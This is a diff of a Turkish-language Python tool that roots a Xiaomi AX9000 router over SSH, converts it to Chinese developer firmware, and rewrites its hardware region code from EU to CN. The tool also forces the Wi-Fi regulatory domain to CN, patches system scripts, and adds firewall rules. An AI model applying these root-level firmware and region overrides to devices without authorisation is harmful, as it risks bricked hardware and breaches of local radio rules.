-    print(c_bold("   AX9000 DOCKER WIPE KORUMASI, USB 3.0 & 4 MB TCP TURBO PAKETI"))
-    print("="*68)
-    print("Bu paket gercek kullanimda tespit edilen 4 kritik AX9000 iyilestirmesini kurar:")
-    print("  1. Xiaomi mi_docker USB disk silme hatasini (wipe bug) kalici yamalar.")
-    print("  2. USB 3.0 SSD kuyruk kararlıligi + 1 GB RAM bellek korumasi ekler.")
-    print("  3. 4 MB TCP/Ag Turbo (rmem/wmem, FastOpen, backlog) ayarlarini kalici yapar.")
-    print("  4. DOCKER-USER WAN guvenlik kalkani kurar & gereksiz baidupan servisini kapatir.")
-    print("-"*68)
 
-    print(c_cyan("[-] Modeme baglaniliyor..."))
-    tn, err = _connect_telnet_session(ip, web_pass, root_pass)
-    if not tn:
+# --- [4] DOCKER WIPE KORUMASI, USB 3.0 & 4 MB TCP TURBO + KALICI WAN KALKANI ---
+def do_ax9000_optimizer(ip, root_pass):
+    print("\n" + "=" * 70)
+    print(c_bold("   AX9000 DOCKER WIPE KORUMASI, USB 3.0 & 4 MB TCP TURBO + WAN KALKANI"))
+    print("=" * 70)
+
+    ssh, err = connect_ssh_session(ip, root_pass)
+    if not ssh:
         print(c_red(f"[HATA] {err}"))
         return False
 
-    ok_model, model_val = _verify_ra70_model(tn)
-    if not ok_model:
-        print(c_red(f"[HATA] Bu cihaz Xiaomi AX9000 (RA70) degil! ({model_val})"))
-        tn.close()
-        return False
-    print(c_green(f"[+] Donanim dogrulandi: Xiaomi AX9000 ({model_val})"))
+    try:
+        ok_model, model_val = verify_ra70_model(ssh)
+        if not ok_model:
+            print(c_red(f"[HATA] Bu cihaz Xiaomi AX9000 (RA70) degil! ({model_val})"))
+            return False
+        print(c_green(f"[+] Donanim dogrulandi: Xiaomi AX9000 ({model_val})"))
 
-    # 1. Patch Xiaomi mi_docker wipe bug
-    print(c_cyan("\n[1/4] Xiaomi mi_docker USB disk silme (wipe) hatasi yamaniyor..."))
-    patch_docker_cmd = (
-        "for f in /usr/sbin/mi_docker_disk_manage.sh /etc/init.d/mi_docker; do "
-        "if [ -f \"$f\" ]; then "
-        "[ -f \"${f}.bak_orig\" ] || cp \"$f\" \"${f}.bak_orig\"; "
-        "sed -i 's|rm -rf \\$MI_DOCKER_PATH|logger -t ax9000_guard \"Blocked mi_docker wipe\"|g' \"$f\"; "
-        "sed -i 's|rm -rf \"\\$MI_DOCKER_PATH\"|logger -t ax9000_guard \"Blocked mi_docker wipe\"|g' \"$f\"; "
-        "sed -i 's|rm -rf ${MI_DOCKER_PATH}|logger -t ax9000_guard \"Blocked mi_docker wipe\"|g' \"$f\"; "
-        "fi; done; "
-        "uci set mi_docker.settings.enabled='1' 2>/dev/null && uci commit mi_docker 2>/dev/null || true"
-    )
-    tn.exec_cmd(patch_docker_cmd, timeout=10)
-    print(c_green("[+] mi_docker betikleri yedeklendi (.bak_orig) ve disk silme komutlari etkisizlestirildi!"))
+        # 1. mi_docker wipe bug tam hedef yamasi
+        print(c_cyan("\n[1/4] Xiaomi mi_docker USB disk silme (wipe) hatasi yamaniyor..."))
+        ssh.exec_cmd(build_mi_docker_patch_cmd(), timeout=10)
+        print(c_green("[+] mi_docker betikleri yedeklendi (.bak_orig) ve yalnizca kok silme komutlari korumaya alindi."))
 
-    # 2. Persistent USB 3.0 SSD stability + 4 MB TCP Network Turbo in /etc/rc.local
-    print(c_cyan("\n[2/4] USB 3.0 SSD kararlilik & 4 MB TCP Ag Turbo (/etc/rc.local) yaziliyor..."))
-    rc_setup_cmd = (
-        "touch /etc/rc.local; "
-        "sed -i '/# === AX9000 v2.0 TURBO START ===/,/# === AX9000 v2.0 TURBO END ===/d' /etc/rc.local; "
-        "cat << 'EOF' > /tmp/ax9000_v2_turbo.sh\n"
-        "# === AX9000 v2.0 TURBO START ===\n"
-        "iw reg set CN 2>/dev/null || true\n"
-        "sysctl -w vm.overcommit_memory=1 >/dev/null 2>&1\n"
-        "sysctl -w vm.dirty_background_bytes=524288 >/dev/null 2>&1\n"
-        "sysctl -w vm.dirty_bytes=1572864 >/dev/null 2>&1\n"
-        "sysctl -w net.core.rmem_max=4194304 >/dev/null 2>&1\n"
-        "sysctl -w net.core.wmem_max=4194304 >/dev/null 2>&1\n"
-        "sysctl -w net.ipv4.tcp_rmem='4096 87380 4194304' >/dev/null 2>&1\n"
-        "sysctl -w net.ipv4.tcp_wmem='4096 65536 4194304' >/dev/null 2>&1\n"
-        "sysctl -w net.core.netdev_max_backlog=2000 >/dev/null 2>&1\n"
-        "sysctl -w net.ipv4.tcp_fastopen=3 >/dev/null 2>&1\n"
-        "for d in /sys/block/sd*; do\n"
-        "  [ -d \"$d/queue\" ] || continue\n"
-        "  echo noop > \"$d/queue/scheduler\" 2>/dev/null || echo none > \"$d/queue/scheduler\" 2>/dev/null || true\n"
-        "  echo 32 > \"$d/queue/max_sectors_kb\" 2>/dev/null || true\n"
-        "  echo 8 > \"$d/queue/nr_requests\" 2>/dev/null || true\n"
-        "done\n"
-        "# === AX9000 v2.0 TURBO END ===\n"
-        "EOF\n"
-        "if grep -q '^exit 0' /etc/rc.local; then "
-        "awk 'FNR==NR{b=b $0 \"\\n\"; next} /^exit 0/{printf \"%s\", b} {print}' /tmp/ax9000_v2_turbo.sh /etc/rc.local > /tmp/rc.local.new && mv /tmp/rc.local.new /etc/rc.local; "
-        "else cat /tmp/ax9000_v2_turbo.sh >> /etc/rc.local; fi; "
-        "chmod +x /etc/rc.local; sh /tmp/ax9000_v2_turbo.sh; rm -f /tmp/ax9000_v2_turbo.sh"
-    )
-    tn.exec_cmd(rc_setup_cmd, timeout=12)
-    rmem_check = tn.exec_cmd("cat /proc/sys/net/core/rmem_max /proc/sys/net/ipv4/tcp_fastopen", timeout=5)
-    if "4194304" in rmem_check:
-        print(c_green("[+] 4 MB TCP Turbo (rmem/wmem=4194304, FastOpen=3) ve USB 3.0 kuyruk ayarlari aktif & kalici!"))
-    else:
-        print(c_yellow("[!] Turbo blogu /etc/rc.local dosyasina eklendi (yeniden baslatma sonrasi tam aktiflesir)."))
+        # 2. USB 3.0 & 4 MB TCP Turbo (/etc/rc.local)
+        print(c_cyan("\n[2/4] USB 3.0 SSD kararlilik & 4 MB TCP Ag Turbo (/etc/rc.local) yaziliyor..."))
+        rc_setup_cmd = (
+            "touch /etc/rc.local; "
+            "sed -i '/# === AX9000 v2.0 TURBO START ===/,/# === AX9000 v2.0 TURBO END ===/d' /etc/rc.local; "
+            "cat << 'EOF' > /tmp/ax9000_v2_turbo.sh\n"
+            "# === AX9000 v2.0 TURBO START ===\n"
+            "iw reg set CN 2>/dev/null || true\n"
+            "sysctl -w vm.overcommit_memory=1 >/dev/null 2>&1\n"
+            "sysctl -w vm.dirty_background_bytes=524288 >/dev/null 2>&1\n"
+            "sysctl -w vm.dirty_bytes=1572864 >/dev/null 2>&1\n"
+            "sysctl -w net.core.rmem_max=4194304 >/dev/null 2>&1\n"
+            "sysctl -w net.core.wmem_max=4194304 >/dev/null 2>&1\n"
+            "sysctl -w net.ipv4.tcp_rmem='4096 87380 4194304' >/dev/null 2>&1\n"
+            "sysctl -w net.ipv4.tcp_wmem='4096 65536 4194304' >/dev/null 2>&1\n"
+            "sysctl -w net.core.netdev_max_backlog=2000 >/dev/null 2>&1\n"
+            "sysctl -w net.ipv4.tcp_fastopen=3 >/dev/null 2>&1\n"
+            "for d in /sys/block/sd*; do\n"
+            "  [ -d \"$d/queue\" ] || continue\n"
+            "  echo noop > \"$d/queue/scheduler\" 2>/dev/null || echo none > \"$d/queue/scheduler\" 2>/dev/null || true\n"
+            "  echo 32 > \"$d/queue/max_sectors_kb\" 2>/dev/null || true\n"
+            "  echo 8 > \"$d/queue/nr_requests\" 2>/dev/null || true\n"
+            "done\n"
+            "# === AX9000 v2.0 TURBO END ===\n"
+            "EOF\n"
+            "if grep -q '^exit 0' /etc/rc.local; then "
+            "awk 'FNR==NR{b=b $0 \"\\n\"; next} /^exit 0/{printf \"%s\", b} {print}' "
+            "/tmp/ax9000_v2_turbo.sh /etc/rc.local > /tmp/rc.local.new && mv /tmp/rc.local.new /etc/rc.local; "
+            "else cat /tmp/ax9000_v2_turbo.sh >> /etc/rc.local; fi; "
+            "chmod +x /etc/rc.local; sh /tmp/ax9000_v2_turbo.sh; rm -f /tmp/ax9000_v2_turbo.sh"
+        )
+        ssh.exec_cmd(rc_setup_cmd, timeout=12)
+        rmem_check, _ = ssh.exec_cmd("cat /proc/sys/net/core/rmem_max /proc/sys/net/ipv4/tcp_fastopen", timeout=5)
+        if "4194304" in rmem_check:
+            print(c_green("[+] 4 MB TCP Turbo ve USB 3.0 ayarlari aktif & kalici."))
+        else:
+            print(c_yellow("[!] Turbo blogu /etc/rc.local icine eklendi (reboot sonrasi aktiflesir)."))
 
-    # 3. Persistent DOCKER-USER WAN Shield
-    print(c_cyan("\n[3/4] DOCKER-USER WAN Guvenlik Kalkani kuruluyor..."))
-    fw_cmd = (
-        "WAN_IF=$(uci -q get network.wan.ifname || echo eth4); "
-        "WAN_IF=$(echo $WAN_IF | awk '{print $1}'); "
-        "[ -n \"$WAN_IF\" ] || WAN_IF=eth4; "
-        "touch /etc/firewall.user; "
-        "sed -i '/# AX9000_V2_DOCKER_WAN_SHIELD/d' /etc/firewall.user; "
-        "echo \"iptables -L DOCKER-USER >/dev/null 2>&1 && (iptables -C DOCKER-USER -i $WAN_IF -m conntrack ! --ctstate RELATED,ESTABLISHED -j DROP 2>/dev/null || iptables -I DOCKER-USER 1 -i $WAN_IF -m conntrack ! --ctstate RELATED,ESTABLISHED -j DROP) # AX9000_V2_DOCKER_WAN_SHIELD\" >> /etc/firewall.user; "
-        "iptables -L DOCKER-USER >/dev/null 2>&1 && (iptables -C DOCKER-USER -i $WAN_IF -m conntrack ! --ctstate RELATED,ESTABLISHED -j DROP 2>/dev/null || iptables -I DOCKER-USER 1 -i $WAN_IF -m conntrack ! --ctstate RELATED,ESTABLISHED -j DROP) || true; "
-        "echo \"WAN_SHIELD_IF=$WAN_IF\""
-    )
-    fw_out = tn.exec_cmd(fw_cmd, timeout=8)
-    m_wan = re.search(r'WAN_SHIELD_IF=(\S+)', fw_out)
-    wan_name = m_wan.group(1) if m_wan else "eth4"
-    print(c_green(f"[+] DOCKER-USER WAN kalkani ({wan_name}) /etc/firewall.user icine kalici olarak eklendi!"))
+        # 3. Kalici IPv4 DOCKER-USER + IPv6 WAN Guvenlik Kalkani
+        print(c_cyan("\n[3/4] IPv4 DOCKER-USER + IPv6 WAN Kalkani & /etc/config/firewall baglantisi kuruluyor..."))
+        fw_out, _ = ssh.exec_cmd(build_docker_firewall_cmd(), timeout=15)
+        m_wan = re.search(r"WAN_SHIELD_IF=(\S+)", fw_out)
+        wan_name = m_wan.group(1) if m_wan else "eth4"
+        print(c_green(f"[+] IPv4/IPv6 WAN kalkani ({wan_name}) /etc/firewall.user ve /etc/config/firewall icine kalici baglandi!"))
 
-    # 4. Disable unused China-only baidupan bloat service
-    print(c_cyan("\n[4/4] Gereksiz Cin servisi (baidupan) kontrol ediliyor..."))
-    tn.exec_cmd("if [ -x /etc/init.d/baidupan ]; then /etc/init.d/baidupan stop >/dev/null 2>&1; /etc/init.d/baidupan disable >/dev/null 2>&1; fi", timeout=6)
-    print(c_green("[+] baidupan servisi devre disi birakildi (varsa)."))
+        # 4. Gereksiz baidupan servisini kapat
+        print(c_cyan("\n[4/4] Gereksiz baidupan servisi devre disi birakiliyor..."))
+        ssh.exec_cmd(
+            "if [ -x /etc/init.d/baidupan ]; then /etc/init.d/baidupan stop >/dev/null 2>&1; /etc/init.d/baidupan disable >/dev/null 2>&1; fi",
+            timeout=6,
+        )
+        print(c_bold(c_green("\n[+] TAMAMLANDI! AX9000 Stabilite, Docker Korumasi ve kalici WAN Kalkani aktif.")))
+        return True
+    finally:
+        ssh.close()
 
-    print(c_bold(c_green("\n[+] TAMAMLANDI! AX9000 Stabilite, Docker Korumasi ve 4 MB Ag Turbo aktif!")))
-    print(c_cyan("    (Yeniden baslatma gerekmez; tum ayarlar aninda uygulandi ve yeniden baslatmada kalicidir.)"))
-    tn.close()
-    return True
 
-# --- MODEM BILGILERI KONTROL ---
-def do_check_info(ip):
-    print("\n" + "="*68)
-    print(c_bold("                  MODEM DURUM VE BILGI KONTROLU"))
-    print("="*68)
-    gw = XiaomiGateway(ip)
-    if not gw.detect():
+# --- [5] CANLI DURUM, ROM & GUVENLIK TANILAMA ---
+def do_check_info(ip, root_pass=""):
+    print("\n" + "=" * 70)
+    print(c_bold("                  MODEM DURUM VE GUVENLIK KONTROLU"))
+    print("=" * 70)
+    if not validate_ipv4(ip):
+        print(c_red(f"[HATA] Gecersiz IPv4 adresi: {ip}"))
+        return
+
+    ri = XiaomiRouterInfo(ip)
+    if not ri.detect():
         print(c_red(f"[HATA] {ip} adresindeki modeme ulasilamadi."))
         return
 
-    print(f"Modem Modeli       : {c_green(gw.device_info.get('hardware', 'Bilinmiyor'))}")
-    print(f"Yazilim Surumu     : {c_green(gw.device_info.get('rom_version', 'Bilinmiyor'))}")
-    print(f"MAC Adresi         : {c_cyan(gw.device_info.get('mac', 'Bilinmiyor'))}")
+    hw = ri.info.get("hardware", "Bilinmiyor")
+    rom = ri.info.get("rom_version", "Bilinmiyor")
+    cc = ri.info.get("countrycode", "Bilinmiyor")
+    lang = ri.info.get("language", "Bilinmiyor")
 
-    try:
-        r_init = requests.get(f"http://{ip}/cgi-bin/luci/api/xqsystem/init_info", timeout=3).json()
-        cc = r_init.get('countrycode', 'Bilinmiyor')
-        lang = r_init.get('language', 'Bilinmiyor')
-        print(f"Aktif Bolge Kodu   : {c_green(cc) if cc == 'CN' else c_yellow(cc)}  (Dil: {lang})")
-    except Exception:
-        pass
-    
+    print(f"Modem Modeli       : {c_green(hw)}")
+    print(f"Yazilim Surumu     : {c_green(rom)}")
+    print(f"Aktif Bolge Kodu   : {c_green(cc) if cc == 'CN' else c_yellow(cc)}  (Dil: {lang})")
+
     p80 = test_port(ip, 80)
     p22 = test_port(ip, 22)
     p23 = test_port(ip, 23)
-    p19553 = test_port(ip, 19553)
 
     print(f"Web Portu (80)     : {c_green('ACIK') if p80 else c_red('KAPALI')}")
-    print(f"SSH Portu (22)     : {c_green('ACIK (Kalici Root)') if p22 else c_yellow('KAPALI')}")
-    print(f"Telnet Portu (23)  : {c_green('ACIK') if p23 else c_yellow('KAPALI')}")
-    print(f"Mesh Portu (19553) : {c_green('ACIK (Uyumlu)') if p19553 else c_red('KAPALI')}")
+    print(f"SSH Portu (22)     : {c_green('ACIK') if p22 else c_yellow('KAPALI')}")
+    print(f"Telnet Portu (23)  : {c_red('ACIK (RISK - [2] ile kapatin!)') if p23 else c_green('KAPALI (Guvenli)')}")
 
-    # Optional deep check when Telnet is open with default credentials
-    if p23:
-        tn, _ = _connect_telnet_session(ip, web_pass="", root_pass="root")
-        if tn:
-            try:
-                diag = tn.exec_cmd(
-                    "echo ATF=$(nvram get atf); "
-                    "echo BOOT_WAIT=$(nvram get boot_wait); "
-                    "echo BDATA_CC=$(bdata get CountryCode 2>/dev/null); "
-                    "echo API=$(uci -q get miwifi.server.API); "
-                    "echo RMEM=$(cat /proc/sys/net/core/rmem_max 2>/dev/null); "
-                    "grep -q 'AX9000 v2.0 TURBO' /etc/rc.local 2>/dev/null && echo TURBO=AKTIF || echo TURBO=PASIF; "
-                    "grep -q 'Blocked mi_docker wipe' /usr/sbin/mi_docker_disk_manage.sh 2>/dev/null && echo WIPE_GUARD=AKTIF || echo WIPE_GUARD=PASIF",
-                    timeout=6
-                )
-                vals = {}
-                for line in diag.splitlines():
-                    if '=' in line and not line.startswith('echo '):
-                        k, v = line.strip().split('=', 1)
-                        vals[k.strip()] = v.strip()
-                if vals:
-                    print("-"*68)
-                    print(c_bold("  Derin Sistem Ozeti (Canli Okuma):"))
-                    print(f"  Bootloader       : atf={c_green(vals.get('ATF','?'))} | boot_wait={c_green(vals.get('BOOT_WAIT','?'))}")
-                    b_cc = vals.get('BDATA_CC', '?')
-                    print(f"  Donanim BData    : CountryCode={c_green(b_cc) if b_cc=='CN' else c_yellow(b_cc)}")
-                    api = vals.get('API', '?')
-                    print(f"  MiWiFi Bulut API : {c_green(api) if api=='api.miwifi.com' else c_yellow(api)}")
-                    print(f"  v2.0 Ag Turbo    : {c_green(vals.get('TURBO','?'))} (rmem_max={vals.get('RMEM','?')})")
-                    print(f"  Docker Wipe Kor. : {c_green(vals.get('WIPE_GUARD','?'))}")
-            except Exception:
-                pass
-            finally:
-                tn.close()
+    if p22 and root_pass:
+        ssh, err = connect_ssh_session(ip, root_pass)
+        if not ssh:
+            print(c_yellow(f"[!] Derin SSH kontrolu atlandi: {err}"))
+            return
+        try:
+            diag, _ = ssh.exec_cmd(
+                "echo ATF=$(nvram get atf); "
+                "echo BOOT_WAIT=$(nvram get boot_wait); "
+                "echo TELNET_EN=$(nvram get telnet_en); "
+                "echo BDATA_CC=$(bdata get CountryCode 2>/dev/null); "
+                "echo API=$(uci -q get miwifi.server.API); "
+                "echo RMEM=$(cat /proc/sys/net/core/rmem_max 2>/dev/null); "
+                "grep -q '/etc/firewall.user' /etc/config/firewall 2>/dev/null && echo FW_INC=/etc/firewall.user || echo FW_INC=YOK; "
+                "grep -q 'AX9000 v2.0 TURBO' /etc/rc.local 2>/dev/null && echo TURBO=AKTIF || echo TURBO=PASIF; "
+                "grep -q 'Blocked mi_docker wipe' /usr/sbin/mi_docker_disk_manage.sh /etc/init.d/mi_docker 2>/dev/null && echo WIPE_GUARD=AKTIF || echo WIPE_GUARD=PASIF; "
+                "grep -Eq '^[[:space:]]*[^#].*ssh_patch\\.sh' /etc/crontabs/root 2>/dev/null && echo LEGACY_CRON=VAR || echo LEGACY_CRON=YOK",
+                timeout=8,
+            )
+            vals = {}
+            for line in diag.splitlines():
+                if "=" in line:
+                    k, v = line.strip().split("=", 1)
+                    vals[k.strip()] = v.strip()
+            if vals:
+                print("-" * 70)
+                print(c_bold("  Derin Sistem & Guvenlik Ozeti (SSH):"))
+                print(f"  Bootloader       : atf={c_green(vals.get('ATF','?'))} | boot_wait={c_green(vals.get('BOOT_WAIT','?'))}")
+                b_cc = vals.get("BDATA_CC", "?")
+                print(f"  Donanim BData    : CountryCode={c_green(b_cc) if b_cc == 'CN' else c_yellow(b_cc)}")
+                print(f"  MiWiFi Bulut API : {vals.get('API', '?')}")
+                print(f"  v2.0 Ag Turbo    : {c_green(vals.get('TURBO','?'))} (rmem_max={vals.get('RMEM','?')})")
+                print(f"  Docker Wipe Kor. : {c_green(vals.get('WIPE_GUARD','?'))}")
+                fw_inc = vals.get("FW_INC", "YOK")
+                print(f"  WAN Kalkan Inc.  : {c_green(fw_inc) if fw_inc == '/etc/firewall.user' else c_red('BAGLI DEGIL ([4] calistirin)')}")
+                lc = vals.get("LEGACY_CRON", "YOK")
+                print(f"  Eski 1dk Cron    : {c_red('VAR ([2] ile temizleyin!)') if lc == 'VAR' else c_green('YOK (Temiz)')}")
+        finally:
+            ssh.close()
+
 
 # --- ANA MENU ---
 def main():
     while True:
-        print("\n" + "="*68)
-        print(c_bold(c_cyan("   XIAOMI AX9000 (RA70) GLOBAL -> CIN DEV 1.0.140 ARACI v2.0")))
-        print(c_bold("   Secure Boot Korumali | Saf CN & Mi Home | BData | USB/TCP Turbo"))
-        print("="*68)
-        print("  [1] Modemi Cin Gelistirici (1.0.140 Develop) Surumune Yukselt")
-        print("  [2] Cin Surumunde Kalici Root SSH Kur (Kullanici: root / Sifre: root)")
-        print("  [3] Saf CN + Mi Home Duzeltmesi & Kalici Donanim BData (EU -> CN)")
-        print("  [4] Docker Wipe Korumasi, USB 3.0 & 4 MB TCP Turbo + WAN Kalkani")
-        print("  [5] Modem Durumunu, Bolge Kodunu ve Acik Portlari Kontrol Et")
+        print("\n" + "=" * 70)
+        print(c_bold(c_cyan(f"   XIAOMI AX9000 (RA70) GLOBAL -> CIN DEV 1.0.140 ARACI v{VERSION}")))
+        print(c_bold("   Sifreli SSH | SHA-256 | Cift Yuva | Sifir Kilitlenme | WAN Kalkani"))
+        print("=" * 70)
+        print("  [1] Modemi Cin Gelistirici (1.0.140 Dev) Surumune Yukselt (SSH)")
+        print("  [2] Guclu Root SSH Sifresi + Acilis Kaliciligi + Telnet Kapatma")
+        print("  [3] Saf CN + Mi Home Onarimi & Kalici Donanim BData (EU -> CN)")
+        print("  [4] Docker Wipe Korumasi, USB 3.0 & 4 MB TCP Turbo + Kalici WAN Kalkani")
+        print("  [5] Modem Durumu, Bolge Kodu ve Guvenlik Kontrolu")
         print("  [0] Cikis")
-        print("="*68)
+        print("=" * 70)
 
         secim = input(c_bold("Lutfen bir islem secin [0-5]: ")).strip()
-        if secim == '0':
+        if secim == "0":
             print("\nCikis yapiliyor...")
             break
-        elif secim == '1':
+        elif secim in ("1", "2", "3", "4"):
             ip = input("\nModem IP adresi [Varsayilan: 192.168.31.1]: ").strip() or "192.168.31.1"
-            pwd = input("Modem Web Yonetici Sifresi: ").strip()
-            if not pwd:
-                print(c_red("[!] Web sifresi bos birakilamaz!"))
+            if not validate_ipv4(ip):
+                print(c_red(f"[!] Gecersiz IPv4 adresi: {ip}"))
                 continue
-            do_flash_process(ip, pwd)
-            input("\nMenuye donmek icin Enter'a basin...")
-        elif secim == '2':
-            ip = input("\nModem IP adresi [Varsayilan: 192.168.31.1]: ").strip() or "192.168.31.1"
-            pwd = input("Modem Web Yonetici Sifresi: ").strip()
-            if not pwd:
-                print(c_red("[!] Web sifresi bos birakilamaz!"))
+            rpwd = getpass.getpass("Modem Root SSH Sifresi: ")
+            if not rpwd:
+                print(c_red("[!] Root SSH sifresi bos birakilamaz!"))
                 continue
-            do_setup_ssh(ip, pwd)
+            if secim == "1":
+                do_flash_process(ip, rpwd)
+            elif secim == "2":
+                do_setup_ssh(ip, rpwd)
+            elif secim == "3":
+                do_pure_cn_conversion(ip, rpwd)
+            elif secim == "4":
+                do_ax9000_optimizer(ip, rpwd)
             input("\nMenuye donmek icin Enter'a basin...")
-        elif secim == '3':
+        elif secim == "5":
             ip = input("\nModem IP adresi [Varsayilan: 192.168.31.1]: ").strip() or "192.168.31.1"
-            pwd = input("Modem Web Yonetici Sifresi (Telnet aciksa bos gecilebilir): ").strip()
-            rpwd = input("Root Telnet Sifresi [Varsayilan: root]: ").strip() or "root"
-            do_pure_cn_conversion(ip, pwd, rpwd)
-            input("\nMenuye donmek icin Enter'a basin...")
-        elif secim == '4':
-            ip = input("\nModem IP adresi [Varsayilan: 192.168.31.1]: ").strip() or "192.168.31.1"
-            pwd = input("Modem Web Yonetici Sifresi (Telnet aciksa bos gecilebilir): ").strip()
-            rpwd = input("Root Telnet Sifresi [Varsayilan: root]: ").strip() or "root"
-            do_ax9000_optimizer(ip, pwd, rpwd)
-            input("\nMenuye donmek icin Enter'a basin...")
-        elif secim == '5':
-            ip = input("\nModem IP adresi [Varsayilan: 192.168.31.1]: ").strip() or "192.168.31.1"
-            do_check_info(ip)
+            rpwd = getpass.getpass("Derin kontrol icin Root SSH Sifresi (istege bagli, bos gecilebilir): ")
+            do_check_info(ip, rpwd)
             input("\nMenuye donmek icin Enter'a basin...")
         else:
             print(c_red("\nGecersiz secim, lutfen tekrar deneyin."))
 
-if __name__ == '__main__':
+
+if __name__ == "__main__":
     try:
         main()
     except (KeyboardInterrupt, EOFError):
